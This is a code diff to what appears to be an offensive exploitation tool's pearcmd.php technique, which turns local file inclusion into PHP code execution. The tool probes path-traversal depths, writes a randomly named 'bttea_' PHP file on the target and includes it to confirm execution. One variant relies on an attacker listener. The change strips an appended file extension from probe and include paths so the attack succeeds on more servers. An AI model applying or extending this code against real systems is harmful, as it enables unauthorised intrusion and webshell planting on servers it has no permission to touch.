@@ -179,12 +179,16 @@ class PearcmdTechnique(BaseTechnique):
         move = self.config.move
         start_depth = self.config.found_move
 
+        ext = self.config.suffix_ext
+
         for depth in range(start_depth, move + 1):
             for path in paths:
                 if depth:
                     probe_path = '../' * depth + path.lstrip('/')
                 else:
                     probe_path = path
+                if ext and probe_path.endswith(ext):
+                    probe_path = probe_path[:-len(ext)]
                 depth_info = f" (depth {depth})" if depth else ''
                 self.logger.info(
                     f"testing pearcmd.php at '{probe_path}'{depth_info}")
@@ -253,6 +257,7 @@ class PearcmdTechnique(BaseTechnique):
 
         No outbound connection from the target is required.
         """
+        ext = self.config.suffix_ext
         marker = random_string()
         shell_name = f'bttea_{random_string()}.php'
         # Use <?= short echo tag — no whitespace needed after the
@@ -290,6 +295,8 @@ class PearcmdTechnique(BaseTechnique):
             # Verify by including the written file
             include_path = (traversal + shell_path.lstrip('/')
                             if traversal else shell_path)
+            if ext and include_path.endswith(ext):
+                include_path = include_path[:-len(ext)]
             resp2, _ = self._inject_payload(
                 include_path, injection_index, parts, http_method)
 
@@ -335,6 +342,7 @@ class PearcmdTechnique(BaseTechnique):
         Requires the target server to reach the attacker's listener.
         """
         cfg = self.config
+        ext = cfg.suffix_ext
         marker = random_string()
         shell_name = f'bttea_{random_string()}.php'
         php_body = f'<?php echo "{marker}"; ?>'
@@ -402,6 +410,8 @@ class PearcmdTechnique(BaseTechnique):
             abs_path = f'{base}/{shell_name}'
             include_path = (traversal + abs_path.lstrip('/')
                             if traversal else abs_path)
+            if ext and include_path.endswith(ext):
+                include_path = include_path[:-len(ext)]
             self.logger.debug(
                 f"trying to include '{include_path}'")
 
